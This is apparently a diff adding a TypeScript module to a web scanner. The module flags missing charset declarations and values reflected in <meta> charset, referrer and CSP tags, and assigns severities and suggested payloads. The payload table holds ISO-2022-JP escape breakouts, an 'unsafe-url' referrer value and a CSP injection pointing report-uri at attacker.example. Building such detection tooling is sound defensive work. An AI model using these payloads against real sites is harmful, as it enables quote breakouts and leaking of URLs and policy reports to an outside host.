@@ -1,0 +1,139 @@
+import type { GadgetType, SeverityTier } from "../core/types.js";
+
+// A page with no declared charset (docs/reflection-gap-plan.md, Q13) and values reflected in
+// a <meta> tag (Q22).
+
+// ISO-2022-JP escapes: ESC ( J makes "\" a yen sign (a backslash escape stops escaping);
+// ESC $ B switches to two-byte JIS X 0208 and swallows the next char (a closing quote).
+export const CHARSET_ESCAPES = ["\u001b$B", "\u001b(J"];
+
+const CHARSET = {
+  quoted: "Charset Sniffing (ISO-2022-JP, quoted)",
+  other: "Charset Sniffing (ISO-2022-JP)",
+  none: "No Charset Declared",
+};
+
+export const CHARSET_LABEL = /^charset sniffing \(iso-2022-jp(?:, quoted)?\)$|^no charset declared$/;
+
+function contentTypeOf(response: any): string {
+  const ct = response?.getHeader?.("Content-Type");
+  return (Array.isArray(ct) ? ct[0] : ct) ?? "";
+}
+
+// An HTML response that declares no charset in its Content-Type, a <meta> or a BOM: the
+// browser guesses one, and escape sequences in reflected text can make it pick ISO-2022-JP.
+export function lacksCharset(response: any, body: string): boolean {
+  const ct = contentTypeOf(response).toLowerCase();
+  if (!ct.startsWith("text/html")) return false;
+  if (/charset\s*=/.test(ct) || body.startsWith("\uFEFF")) return false;
+  return !/<meta\b[^>]*charset\s*=/i.test(body);
+}
+
+// `escapes`: whether either escape came back raw. A quoted attribute or JS string is where a
+// swallowed quote or a dead backslash breaks out.
+export function charsetLabel(escapes: boolean, context: string): string {
+  if (!escapes) return CHARSET.none;
+  return /\((["'])\)/.test(context) ? CHARSET.quoted : CHARSET.other;
+}
+
+export function charsetSeverity(label: string): SeverityTier {
+  if (label === CHARSET.quoted) return "high";
+  if (label === CHARSET.other) return "medium";
+  return "low";
+}
+
+const META = {
+  charset: "Meta Charset Control",
+  charsetBody: "Meta Charset Control (body reflection)",
+  referrer: "Meta Referrer Policy",
+  csp: "Meta CSP",
+  cspReport: "Meta CSP (report-uri)",
+};
+
+export const META_LABEL = /^meta (?:charset control(?: \(body reflection\))?|referrer policy|csp(?: \(report-uri\))?)$/;
+
+export type MetaKind = "charset" | "referrer" | "csp";
+
+function attr(tag: string, name: string): string | undefined {
+  const m = new RegExp(`\\b${name}\\s*=\\s*(?:"([^"]*)"|'([^']*)'|([^\\s>]*))`, "i").exec(tag);
+  return m ? (m[1] ?? m[2] ?? m[3] ?? "") : undefined;
+}
+
+// The meta tag a reflection of `value` sits in, and for a CSP whether it lands in report-uri.
+export function metaTagAt(
+  body: string, value: string, matches: Array<[number, number]>,
+): { kind: MetaKind; reportUri: boolean } | undefined {
+  for (const m of body.matchAll(/<meta\b[^>]*>/gi)) {
+    const start = m.index ?? 0;
+    const end = start + m[0].length;
+    if (!matches.some(([s]) => s >= start && s < end)) continue;
+    const tag = m[0];
+    const equiv = attr(tag, "http-equiv")?.toLowerCase();
+    const content = attr(tag, "content") ?? "";
+    if (attr(tag, "charset")?.includes(value)) return { kind: "charset", reportUri: false };
+    if (equiv === "content-type" && /charset\s*=/i.test(content)) return { kind: "charset", reportUri: false };
+    if (attr(tag, "name")?.toLowerCase() === "referrer") return { kind: "referrer", reportUri: false };
+    if (equiv === "content-security-policy") {
+      const directive = content.split(";").find((d) => d.includes(value)) ?? "";
+      return { kind: "csp", reportUri: /^\s*report-(?:uri|to)\b/i.test(directive) };
+    }
+  }
+  return undefined;
+}
+
+// `chars` are the breakout chars that arrived: ";" lets a CSP value add its own report-uri.
+export function metaLabel(found: { kind: MetaKind; reportUri: boolean }, chars: string[]): string {
+  if (found.kind === "charset") return META.charset;
+  if (found.kind === "referrer") return META.referrer;
+  return found.reportUri || chars.includes(";") ? META.cspReport : META.csp;
+}
+
+// A meta charset is high once something else in the body can be re-read in the new charset.
+export function metaWithBody(label: string, otherReflection: boolean): string {
+  return label === META.charset && otherReflection ? META.charsetBody : label;
+}
+
+export function metaSeverity(label: string): SeverityTier {
+  if (label === META.charsetBody) return "high";
+  if (label === META.cspReport) return "medium";
+  return "low";
+}
+
+export function charsetMetaGadget(label: string): GadgetType | undefined {
+  if (label === CHARSET.none) return "no-charset";
+  if (label === META.charset) return "charset-control";
+  if (label === META.referrer) return "referrer-policy";
+  if (label === META.csp) return "meta-csp";
+  return undefined;
+}
+
+const ASSESSMENT: Record<string, string> = {
+  [CHARSET.quoted]: "No charset is declared and ISO-2022-JP escapes reflect raw: a browser that "
+    + "detects ISO-2022-JP lets `ESC $ B` swallow the closing quote or `ESC ( J` turn `\\` into `¥`",
+  [CHARSET.other]: "No charset is declared and ISO-2022-JP escapes reflect raw: a browser can be "
+    + "made to decode the page as ISO-2022-JP",
+  [CHARSET.none]: "No charset is declared: a reflection that keeps an escape sequence would let "
+    + "a browser pick ISO-2022-JP",
+  [META.charset]: "The value sets the page's charset in a <meta> tag",
+  [META.charsetBody]: "The value sets the page's charset in a <meta> tag, and other reflected text "
+    + "can be re-read in it (UTF-7, ISO-2022-JP)",
+  [META.referrer]: "The value sets the page's referrer policy: `unsafe-url` leaks full URLs",
+  [META.csp]: "The value sits in a <meta> Content-Security-Policy",
+  [META.cspReport]: "The value can set a <meta> Content-Security-Policy report URI",
+};
+
+export function charsetMetaAssessment(label: string): string | undefined {
+  return ASSESSMENT[label];
+}
+
+const PAYLOAD: Record<string, string> = {
+  [CHARSET.quoted]: "%1B$B",
+  [CHARSET.other]: "%1B(J",
+  [META.charsetBody]: "UTF-7",
+  [META.referrer]: "unsafe-url",
+  [META.cspReport]: "; report-uri https://attacker.example/",
+};
+
+export function charsetMetaPayload(label: string): string | undefined {
+  return PAYLOAD[label];
+}
